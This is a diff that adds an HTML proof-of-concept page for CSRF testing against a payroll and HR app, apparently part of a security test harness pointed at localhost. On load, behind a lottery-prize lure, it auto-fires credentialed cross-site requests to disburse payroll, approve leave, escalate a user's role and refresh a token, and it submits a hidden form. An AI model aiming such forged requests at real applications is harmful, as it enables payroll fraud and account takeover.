@@ -1,0 +1,100 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<title>Totally Harmless Page</title>
+</head>
+<body>
+<!--
+  CSRF proof-of-concept — attacker-controlled page, hosted on a different
+  origin/site than the Sahaj-Karya frontend (e.g. http://127.0.0.1:6061,
+  vs the app at http://localhost:3000 / API at http://localhost:4000).
+
+  Relies purely on ambient browser credentials (cookies auto-attached on a
+  cross-site request) — no secret is known to this page. If the victim has
+  an active Sahaj-Karya session open in another tab, this page fires while
+  they are just browsing, no click required (auto-submit on load).
+
+  Targets:
+    1. POST /api/payroll/batches/:id/disburse — disburse a payroll batch
+    2. PATCH /api/leave/:id/decision      — approve a leave request
+    3. PATCH /api/admin/users/:id/role    — escalate a user's role
+    4. POST /api/auth/refresh             — the one endpoint actually
+       authenticated by an ambient cookie (refresh_token)
+
+  Every attempt is logged to the page and to `window.__csrfPocResults` for a
+  human opening this file directly in a browser. The automated harness
+  (backend/scripts/csrf_demo.ts) additionally captures ground truth at the
+  network layer with Playwright, because a cross-origin CORS-blocked response
+  is invisible to this page's own `fetch()` (the request still reaches the
+  server either way — CORS only hides the *response* from page JS, it does
+  not stop a "simple" request from being sent).
+-->
+<h1>You won the office lottery! Click anywhere to claim your prize.</h1>
+<div id="log" style="font-family: monospace; white-space: pre-wrap;"></div>
+
+<!-- Classic no-JS CSRF vector: a hidden auto-submitting form. Forms cannot
+     set an Authorization header and cannot send an application/json body,
+     which is exactly why this API is not reachable this way — but the
+     ambient refresh_token cookie (if not SameSite=Strict) WOULD ride along. -->
+<form id="formAttack" method="POST" style="display:none"></form>
+
+<script>
+  // Defaults to the real app's default port (4000) for manual reproduction;
+  // the automated harness overrides this via ?api=... to point at its
+  // isolated lab instance for the regression-scenario phase.
+  const API = new URLSearchParams(location.search).get("api") || "http://localhost:4000";
+  const log = (msg) => {
+    document.getElementById("log").textContent += msg + "\n";
+    console.log("[csrf-poc]", msg);
+  };
+  window.__csrfPocResults = {};
+
+  // No custom headers / no JSON body on purpose: that's what keeps a POST a
+  // "simple" cross-origin request (no CORS preflight), which is the most
+  // realistic and most dangerous case — it is exactly what a plain HTML
+  // <form> can send, no attacker JS trickery required. PATCH is never
+  // "simple" (any non-GET/HEAD/POST method always preflights), so those
+  // requests get an extra, earlier layer of protection from CORS itself.
+  async function forgedFetch(name, path, method) {
+    try {
+      const res = await fetch(API + path, { method, credentials: "include" });
+      const text = await res.text().catch(() => "");
+      window.__csrfPocResults[name] = { status: res.status, body: text.slice(0, 300) };
+      log(`${name}: HTTP ${res.status} ${text.slice(0, 120)}`);
+    } catch (err) {
+      // A CORS-blocked "simple" request still reaches the server — this
+      // catch only fires for genuine network errors or preflight failures
+      // (e.g. the PATCH targets below, which the browser never sends at all).
+      window.__csrfPocResults[name] = { status: null, error: String(err) };
+      log(`${name}: fetch()-visible result blocked (CORS/preflight) — ${err}`);
+    }
+  }
+
+  window.addEventListener("load", async () => {
+    log("Forging cross-site requests against " + API + " ...");
+
+    // 1. Disburse a payroll batch — simple POST, no attacker-known Authorization header.
+    await forgedFetch("payroll_disburse", "/api/payroll/batches/demo-batch-id/disburse", "POST");
+
+    // 2. Approve a leave request — PATCH always preflights cross-origin.
+    await forgedFetch("leave_decision", "/api/leave/demo-leave-id/decision", "PATCH");
+
+    // 3. Escalate a user to admin — PATCH always preflights cross-origin.
+    await forgedFetch("admin_role_change", "/api/admin/users/demo-user-id/role", "PATCH");
+
+    // 4. Fetch-based forgery against the one cookie-authenticated endpoint (simple POST).
+    await forgedFetch("refresh_fetch", "/api/auth/refresh", "POST");
+
+    // 5. Classic hidden-form auto-submit against the same endpoint (fires a real
+    //    top-level navigation-style POST; response isn't readable by this page,
+    //    but the request — and whatever cookie rides with it — really is sent).
+    const form = document.getElementById("formAttack");
+    form.action = API + "/api/auth/refresh";
+    form.submit();
+
+    log("Done. See window.__csrfPocResults for structured output.");
+  });
+</script>
+</body>
+</html>
